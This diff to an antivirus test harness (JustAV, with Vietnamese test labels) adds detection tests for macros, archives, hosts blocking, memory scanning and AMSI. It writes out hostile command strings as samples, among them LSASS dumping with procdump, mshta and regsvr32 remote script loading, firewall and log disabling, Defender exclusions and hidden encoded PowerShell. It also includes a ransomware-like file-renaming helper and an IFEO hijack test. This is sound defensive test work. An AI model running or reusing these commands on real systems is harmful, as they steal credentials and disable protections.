@@ -18,6 +18,16 @@ namespace JustAV
         static int failed;
         static void Check(string name, bool ok) { Console.WriteLine((ok ? "PASS  " : "FAIL  ") + name); if (!ok) failed++; }
         static byte[] A(string s) { return Encoding.ASCII.GetBytes(s); }
+        static byte[] FakePe(params string[] strings)
+        {
+            var text = A(string.Join("\n", strings));
+            var b = new byte[0x100 + text.Length];
+            b[0] = (byte)'M'; b[1] = (byte)'Z';
+            BitConverter.GetBytes(0x80).CopyTo(b, 0x3C);
+            b[0x80] = (byte)'P'; b[0x81] = (byte)'E';
+            Array.Copy(text, 0, b, 0x100, text.Length);
+            return b;
+        }
         static bool Wait(Func<bool> f, int ms) { for (int t = 0; t < ms; t += 50) { if (f()) return true; Thread.Sleep(50); } return f(); }
         static byte[] Zip(string name, byte[] data)
         {
@@ -54,6 +64,14 @@ namespace JustAV
                 CloudTests(root);
                 using (var e = new Engine(Path.Combine(root, "behdata")))
                 { var q = new Quarantine(Path.Combine(root, "behdata")); BehaviorTests(e, q, root); }
+                using (var e = new Engine(Path.Combine(root, "newdata")))
+                {
+                    ArchiveMacroTests(e, box);
+                    WebGuardTests();
+                    SystemScanTests(e);
+                    MemoryScanTests(e, Path.Combine(root, "mem"));
+                    AmsiProviderTests();
+                }
                 Screens(root, Path.Combine(root, "ui"));
             }
             finally { Directory.Delete(Lp.X(root).StartsWith(@"\\?\") ? root : @"\\?\" + root, true); }
@@ -75,6 +93,15 @@ namespace JustAV
             Check("đuôi kép", e.ScanBytes("hoadon.pdf.exe", self).Level == Level.Suspicious);
             Check("script tắt sao lưu chỉ là nghi ngờ", e.ScanBytes("a.bat", A("vssadmin.exe delete shadows /all")).Level == Level.Suspicious);
             Check("bat thường là sạch", e.ScanBytes("a.bat", A("@echo off\r\ncopy a b")).Level == Level.Clean);
+            Check("script tắt tường lửa", e.ScanBytes("a.bat", A("netsh advfirewall set allprofiles state off")).Level == Level.Suspicious);
+            Check("script xóa nhật ký", e.ScanBytes("a.bat", A("wevtutil cl System")).Level == Level.Suspicious);
+            Check("script đánh cắp mật khẩu", e.ScanBytes("a.ps1", A("procdump.exe -ma lsass.exe lsass.dmp")).Level == Level.Suspicious);
+            Check("script tải và chạy mshta", e.ScanBytes("a.bat", A("mshta http://example.invalid/x.hta")).Level == Level.Suspicious);
+            Check("lối tắt chạy PowerShell ẩn/mã hóa", e.ScanBytes("shortcut.lnk", Encoding.Unicode.GetBytes("powershell -w hidden -enc AAAA")).Level == Level.Suspicious);
+            Check("lối tắt ngụy trang đuôi kép", e.ScanBytes("hoadon.pdf.lnk", A("x")).Level == Level.Suspicious);
+            Check("PE ghi chú tống tiền", e.ScanBytes("ransom.exe", FakePe("your files are encrypted", "send bitcoin", ".onion")).Level == Level.Suspicious);
+            Check("PE tiêm tiến trình APC", e.ScanBytes("inject.exe", FakePe("VirtualAllocEx", "WriteProcessMemory", "QueueUserAPC")).Level == Level.Suspicious);
+            Check("PE sạch không bị báo nhầm", e.ScanBytes("clean.exe", FakePe("hello world")).Level == Level.Clean);
             Check("file hệ thống sạch", e.ScanFile(Path.Combine(Environment.SystemDirectory, "notepad.exe")).Level == Level.Clean);
             string f = Path.Combine(box, "h.bin"), list = Path.Combine(box, "list.csv");
             File.WriteAllText(f, "noi dung bat ky");
@@ -277,28 +304,50 @@ namespace JustAV
             Check("lệnh: bắt wmic shadowcopy delete", Behavior.MatchDestructive("wmic shadowcopy delete") != null);
             Check("lệnh: bắt lệnh tắt Defender", Behavior.MatchDestructive("powershell -c Set-MpPreference -DisableRealtimeMonitoring $true") != null);
             Check("lệnh: phân biệt mức cao/thấp", Behavior.MatchDestructive("vssadmin delete shadows")[2] == "1" && Behavior.MatchDestructive("cipher /w:C")[2] == "0");
+            Check("lệnh: bắt tắt tường lửa", Behavior.MatchDestructive("netsh advfirewall set allprofiles state off") != null);
+            Check("lệnh: bắt xóa nhật ký", Behavior.MatchDestructive("wevtutil.exe cl System") != null);
+            Check("lệnh: bắt thêm loại trừ Defender", Behavior.MatchDestructive("powershell Add-MpPreference -ExclusionPath C:\\") != null);
+            Check("lệnh: bắt dừng dịch vụ bảo mật", Behavior.MatchDestructive("sc stop WinDefend") != null);
+            Check("lệnh: bắt mshta tải từ mạng", Behavior.MatchDestructive("mshta https://example.invalid/a.hta") != null);
+            Check("lệnh: bắt regsvr32 scrobj", Behavior.MatchDestructive("regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll") != null);
+            Check("lệnh: bắt đánh cắp LSASS", Behavior.MatchDestructive("procdump.exe -ma lsass.exe C:\\temp\\a.dmp") != null);
+            Check("lệnh: bắt tạo tác vụ đáng ngờ", Behavior.MatchDestructive("schtasks /create /tn x /tr powershell -enc AAA") != null);
             Check("lệnh: không báo nhầm lệnh thường", Behavior.MatchDestructive("dir c:\\ /s") == null && Behavior.MatchDestructive("") == null && Behavior.MatchDestructive(null) == null);
 
-            // --- 1. Mồi nhử ransomware: tiến trình sửa tệp mồi bị dừng và cách ly ---
-            string cf = Path.Combine(box, "canary"); Directory.CreateDirectory(cf);
+            // --- 1a. Không còn tạo tệp mồi ẩn; tự dọn tệp mồi của bản cũ ---
+            string legacy = Path.Combine(box, "legacy");
+            Directory.CreateDirectory(legacy);
+            string oldCanary = Path.Combine(legacy, "zzz_justAV_vault.pdf");
+            File.WriteAllText(oldCanary, "justAV ransomware canary. Do not edit or delete.");
+            File.SetAttributes(oldCanary, FileAttributes.Hidden);
+            string keep = Path.Combine(legacy, "~$0_justAV_backup.docx");
+            File.WriteAllText(keep, "du lieu nguoi dung");
+            using (var b = new Behavior(e, q, new List<string> { legacy }, false))
+            {
+                b.Start();
+                Thread.Sleep(300);
+                Check("không tạo tệp mồi mới và dọn tệp mồi cũ", !File.Exists(oldCanary) && Directory.GetFiles(legacy).Length == 1 && File.Exists(keep));
+            }
+
+            // --- 1b. Phát hiện mã hóa tống tiền không cần tệp mồi: đổi hàng loạt tệp sang đuôi .locked ---
+            string cf = Path.Combine(box, "burst"); Directory.CreateDirectory(cf);
+            for (int i = 0; i < 3; i++) File.WriteAllText(Path.Combine(cf, "tai-lieu-" + i + ".txt"), "noi dung " + i);
             using (var b = new Behavior(e, q, new List<string> { cf }, false))
             {
                 var hits = new List<string>();
                 b.Detected += x => { lock (hits) hits.Add(x.Result.Threat + ":" + (x.Item != null)); };
                 b.Info += s => Console.WriteLine("      info: " + s);
                 b.Start();
-                Thread.Sleep(400); // chờ rải tệp mồi
-                string canary = Path.Combine(cf, Behavior.CanaryNames[0]);
-                Check("mồi nhử: đã rải tệp mồi (ẩn)", File.Exists(Lp.X(canary)));
+                Thread.Sleep(300);
                 string helper = Path.Combine(box, "ransim.exe");
-                Compile("class P{static void Main(string[] a){using(var f=System.IO.File.Open(a[0],System.IO.FileMode.Open,System.IO.FileAccess.ReadWrite,System.IO.FileShare.ReadWrite)){for(int i=0;i<120;i++){f.Seek(0,System.IO.SeekOrigin.End);f.WriteByte(7);f.Flush(true);System.Threading.Thread.Sleep(120);}}}}", helper);
+                Compile("class P{static void Main(string[] a){var hs=new System.Collections.Generic.List<System.IO.FileStream>();foreach(var f in System.IO.Directory.GetFiles(a[0],\"*.txt\")){var h=new System.IO.FileStream(f,System.IO.FileMode.Open,System.IO.FileAccess.ReadWrite,System.IO.FileShare.ReadWrite|System.IO.FileShare.Delete);hs.Add(h);h.Seek(0,System.IO.SeekOrigin.End);h.WriteByte(7);h.Flush(true);System.IO.File.Move(f,f+\".locked\");System.Threading.Thread.Sleep(150);}System.Threading.Thread.Sleep(60000);}}", helper);
                 var sw = Stopwatch.StartNew();
-                using (var p = Process.Start(new ProcessStartInfo(helper, "\"" + canary + "\"") { UseShellExecute = false, CreateNoWindow = true }))
+                using (var p = Process.Start(new ProcessStartInfo(helper, "\"" + cf + "\"") { UseShellExecute = false, CreateNoWindow = true }))
                 {
                     bool killed = p.WaitForExit(12000);
-                    Check("mồi nhử: dừng và cách ly tiến trình sửa tệp mồi", killed && Wait(() => !File.Exists(Lp.X(helper)), 5000));
+                    Check("tống tiền: dừng và cách ly tiến trình đổi đuôi hàng loạt", killed && Wait(() => !File.Exists(Lp.X(helper)), 5000));
                     Console.WriteLine("      " + sw.ElapsedMilliseconds + " ms");
-                    Check("mồi nhử: báo đúng loại mã hóa tống tiền", Wait(() => { lock (hits) return hits.Contains("Behavior.MaHoaTongTien:True"); }, 2000));
+                    Check("tống tiền: báo đúng loại mã hóa tống tiền", Wait(() => { lock (hits) return hits.Contains("Behavior.MaHoaTongTien:True"); }, 2000));
                     if (!p.HasExited) p.Kill();
                 }
             }
@@ -318,6 +367,18 @@ namespace JustAV
                     using (var k = Microsoft.Win32.Registry.CurrentUser.OpenSubKey(runKey, true)) k.SetValue(valName, "\"" + mal + "\"");
                     Check("tự khởi động: phát hiện chương trình vừa thêm vào Run", Wait(() => { lock (hits) return hits.Contains(mal); }, 9000));
                     Check("tự khởi động: đã cách ly mẫu thử", !File.Exists(Lp.X(mal)));
+
+                    // Bổ sung: IFEO Debugger (hijack tiến trình hệ thống như sethc.exe) cũng bị bắt.
+                    string mal2 = Path.Combine(box, "ifeo-mau.exe");
+                    File.WriteAllText(mal2, "ifeo " + Engine.TestMarker);
+                    const string ifeoKey = @"Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\justAVBehaviorTest.exe";
+                    try
+                    {
+                        using (var k = Microsoft.Win32.Registry.CurrentUser.CreateSubKey(ifeoKey)) k.SetValue("Debugger", "\"" + mal2 + "\"");
+                        Check("tự khởi động: phát hiện IFEO Debugger mới", Wait(() => { lock (hits) return hits.Contains(mal2); }, 12000));
+                        Check("tự khởi động: đã cách ly mẫu IFEO", !File.Exists(Lp.X(mal2)));
+                    }
+                    finally { Microsoft.Win32.Registry.CurrentUser.DeleteSubKeyTree(ifeoKey, false); }
                 }
                 finally { using (var k = Microsoft.Win32.Registry.CurrentUser.OpenSubKey(runKey, true)) if (k != null) k.DeleteValue(valName, false); }
             }
@@ -342,6 +403,110 @@ namespace JustAV
             using (var b = new Bitmap(f.Width, f.Height)) { f.DrawToBitmap(b, new Rectangle(Point.Empty, b.Size)); b.Save(Path.Combine(AppDomain.CurrentDomain.BaseDirectory, name + ".png")); }
         }
 
+        static void ArchiveMacroTests(Engine e, string box)
+        {
+            Check("macro: AutoOpen + CreateObject là nghi ngờ", e.ScanBytes("Module1.bas", A("Sub AutoOpen()\r\nCreateObject(\"WScript.Shell\").Run \"powershell -w hidden\"\r\nEnd Sub")).Level == Level.Suspicious);
+            Check("macro: lành tính không báo", e.ScanBytes("Module1.bas", A("Sub Hello()\r\nMsgBox \"hi\"\r\nEnd Sub")).Level == Level.Clean);
+            byte[] docm = Zip("word/vbaProject.bin", A("Sub Document_Open()\nCreateObject(\"MSXML2.ServerXMLHTTP\").Open \"GET\", \"http://example.invalid/a\"\nShell \"powershell -w hidden\"\nEnd Sub"));
+            Check("docm: macro độc hại trong vbaProject.bin bị bắt", e.ScanBytes("hoadon.docm", docm).Level == Level.Suspicious);
+            byte[] xlsm = Zip("xl/vbaProject.bin", A("Sub Workbook_Open()\nShell \"calc.exe\"\nEnd Sub"));
+            Check("xlsm: macro lành/simple không báo mã độc", e.ScanBytes("bang.xlsm", xlsm).Level != Level.Malicious);
+            Check("docx: không có macro thì sạch", e.ScanBytes("hoadon.docx", Zip("word/document.xml", A("<w:document>xin chao</w:document>"))).Level == Level.Clean);
+
+            // TAR được giải nén bằng tar.exe có sẵn của Windows.
+            string src = Path.Combine(box, "tarsrc"), tar = Path.Combine(box, "goi-kiem-thu.tar");
+            Directory.CreateDirectory(src);
+            File.WriteAllText(Path.Combine(src, "xoa.bat"), "@echo off\r\nvssadmin.exe delete shadows /all\r\n");
+            var p = Process.Start(new ProcessStartInfo("tar.exe", "-cf \"" + tar + "\" -C \"" + src + "\" xoa.bat") { UseShellExecute = false, CreateNoWindow = true, RedirectStandardError = true, RedirectStandardOutput = true });
+            if (p != null) { p.StandardError.ReadToEnd(); p.WaitForExit(15000); p.Dispose(); }
+            Check("tar: tạo được tệp kiểm thử", File.Exists(tar));
+            var tr = e.ScanFile(tar);
+            Check("tar: giải nén và phát hiện script xóa sao lưu bên trong [" + tr.Threat + "]", tr.Level == Level.Suspicious);
+
+            // 7z được bsdtar tạo và giải nén trên Windows 10/11 (nếu bản tar.exe hỗ trợ ghi 7z).
+            string seven = Path.Combine(box, "goi-kiem-thu.7z");
+            var p7 = Process.Start(new ProcessStartInfo("tar.exe", "-a -cf \"" + seven + "\" -C \"" + src + "\" xoa.bat") { UseShellExecute = false, CreateNoWindow = true, RedirectStandardError = true, RedirectStandardOutput = true });
+            if (p7 != null) { p7.StandardError.ReadToEnd(); p7.WaitForExit(15000); p7.Dispose(); }
+            if (File.Exists(seven))
+            {
+                var r7 = e.ScanFile(seven);
+                Check("7z: giải nén và phát hiện script bên trong [" + r7.Threat + "]", r7.Level == Level.Suspicious);
+            }
+        }
+
+        static void WebGuardTests()
+        {
+            var list = WebGuard.ParseHosts("# comment\n0.0.0.0 bad.example.com\n127.0.0.1 good.example.org # x\n0.0.0.0 bad.example.com\nnot a host\n0.0.0.0 localhost\n0.0.0.0 evil.example.net\r\n");
+            Check("chặn web: chỉ giữ tên miền hợp lệ, bỏ trùng", list.Count == 3 && list.Contains("bad.example.com") && list.Contains("good.example.org") && list.Contains("evil.example.net"));
+            string built = WebGuard.BuildHosts("127.0.0.1 localhost\n", new[] { "a.example.com", "b.example.com" });
+            Check("chặn web: chèn đoạn vào hosts", built.Contains("127.0.0.1 localhost") && built.Contains("0.0.0.0 a.example.com") && built.Contains(WebGuard.StartMarker) && built.Contains(WebGuard.EndMarker));
+            string rebuilt = WebGuard.BuildHosts(built, new[] { "c.example.com" });
+            Check("chặn web: cập nhật lại không nhân bản đoạn cũ", rebuilt.IndexOf(WebGuard.StartMarker) == rebuilt.LastIndexOf(WebGuard.StartMarker) && rebuilt.Contains("0.0.0.0 c.example.com") && !rebuilt.Contains("a.example.com") && rebuilt.Contains("127.0.0.1 localhost"));
+            Check("chặn web: gỡ sạch đoạn của justAV", WebGuard.StripHosts(built).Trim() == "127.0.0.1 localhost");
+        }
+
+        static void SystemScanTests(Engine e)
+        {
+            Check("hệ thống: dịch vụ chạy từ AppData là đáng ngờ", SystemScan.IsSuspiciousServicePath("\"C:\\Users\\X\\AppData\\Local\\Temp\\svc.exe\" -k"));
+            Check("hệ thống: dịch vụ chạy PowerShell là đáng ngờ", SystemScan.IsSuspiciousServicePath("C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -enc AAAA"));
+            Check("hệ thống: dịch vụ chạy PowerShell có ngoặc kép là đáng ngờ", SystemScan.IsSuspiciousServicePath("\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -enc AAAA"));
+            Check("hệ thống: dịch vụ chuẩn không báo", !SystemScan.IsSuspiciousServicePath("C:\\Windows\\System32\\svchost.exe -k netsvcs"));
+            string domain;
+            Check("hệ thống: hosts chặn tên miền cập nhật/diệt virus là đáng ngờ", SystemScan.IsSuspiciousHostsLine("0.0.0.0 windowsupdate.microsoft.com", out domain) && domain == "windowsupdate.microsoft.com");
+            Check("hệ thống: hosts chặn tên miền thường không báo", !SystemScan.IsSuspiciousHostsLine("127.0.0.1 olive.com", out domain));
+            Check("hệ thống: bỏ qua dòng chú thích hosts", !SystemScan.IsSuspiciousHostsLine("# 0.0.0.0 microsoft.com", out domain));
+            var paths = SystemScan.ExtractPaths("\"C:\\Program Files\\App\\a.exe\" --x").ToList();
+            Check("hệ thống: tách đường dẫn từ lệnh tự khởi động", paths.Contains("C:\\Program Files\\App\\a.exe"));
+            var autos = SystemScan.Autostart();
+            Check("hệ thống: đọc được danh sách tự khởi động", autos != null);
+            long now = DateTime.UtcNow.Ticks;
+            Check("lịch quét: chưa từng quét thì đến hạn", Scheduler.IsDue("", now, 24));
+            Check("lịch quét: mới quét 1 giờ trước thì chưa đến hạn", !Scheduler.IsDue((now - TimeSpan.FromHours(1).Ticks).ToString(), now, 24));
+            Check("lịch quét: quét 25 giờ trước thì đến hạn", Scheduler.IsDue((now - TimeSpan.FromHours(25).Ticks).ToString(), now, 24));
+        }
+
+        static void MemoryScanTests(Engine e, string dir)
+        {
+            Directory.CreateDirectory(dir);
+            string exe = Path.Combine(dir, "memhelper.exe");
+            string src = "using System; using System.Text; class P { static byte[] keep; static void Main() { keep = Encoding.ASCII.GetBytes(string.Join(\"-\", new[]{\"LACHAN\",\"ANTIVIRUS\",\"TEST\",\"FILE\"})); Console.WriteLine(\"ready\"); System.Threading.Thread.Sleep(30000); } }";
+            Compile(src, exe);
+            var p = Process.Start(new ProcessStartInfo(exe) { UseShellExecute = false, CreateNoWindow = true, RedirectStandardOutput = true });
+            try
+            {
+                if (p != null)
+                {
+                    p.StandardOutput.ReadLine();
+                    Thread.Sleep(400);
+                    int regions;
+                    var found = MemoryScan.ScanPid(e, p.Id, out regions);
+                    Check("bộ nhớ: phát hiện mẫu thử trong tiến trình đang chạy", found.Any(r => r.Threat == "Memory.MaDocTrongBoNho" && r.NoFile));
+                    Check("bộ nhớ: đã đọc vùng nhớ riêng", regions > 0);
+                }
+                else Check("bộ nhớ: chạy được tiến trình kiểm thử", false);
+            }
+            finally
+            {
+                if (p != null) { try { if (!p.HasExited) p.Kill(); } catch (Exception) { } p.Dispose(); }
+            }
+        }
+
+        static void AmsiProviderTests()
+        {
+            string dll = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, @"..\..\JustAV.Amsi.dll");
+            if (!File.Exists(dll)) dll = Path.Combine(Environment.CurrentDirectory, "JustAV.Amsi.dll");
+            Check("AMSI provider: có tệp JustAV.Amsi.dll", File.Exists(dll));
+            if (!File.Exists(dll)) return;
+            var asm = System.Reflection.Assembly.LoadFrom(Path.GetFullPath(dll));
+            var t = asm.GetType("JustAV.Amsi.AmsiProvider");
+            var score = t == null ? null : t.GetMethod("ScoreBytes", System.Reflection.BindingFlags.Public | System.Reflection.BindingFlags.Static);
+            if (score == null) { Check("AMSI provider: có hàm ScoreBytes", false); return; }
+            int bad = (int)score.Invoke(null, new object[] { A("powershell -w hidden -enc AAAA; vssadmin delete shadows /all") });
+            int clean = (int)score.Invoke(null, new object[] { A("Get-ChildItem C:\\Users") });
+            Check("AMSI provider: chấm điểm script độc hại >= ngưỡng [" + bad + "]", bad >= 50);
+            Check("AMSI provider: script lành dưới ngưỡng [" + clean + "]", clean < 50);
+        }
+
         // Dựng giao diện thật và chụp từng trang vào tests\out.
         static void Screens(string root, string data)
         {
@@ -359,7 +524,7 @@ namespace JustAV
                     var until = DateTime.Now.AddSeconds(3);
                     while (DateTime.Now < until) { Application.DoEvents(); Thread.Sleep(20); }
                     Check("giao diện hiển thị 2 phát hiện", ((ListView)typeof(MainForm).GetField("found", bf).GetValue(form)).Items.Count == 2);
-                    for (int i = 0; i < 5; i++) { form.ShowPage(i); Shot(form, "page" + i); }
+                    for (int i = 0; i < 6; i++) { form.ShowPage(i); Shot(form, "page" + i); }
                     form.Close();
                 }
                 var r = core.Engine.ScanFile(a); var f1 = new Finding { Result = r, Item = core.Quarantine.Add(r) };
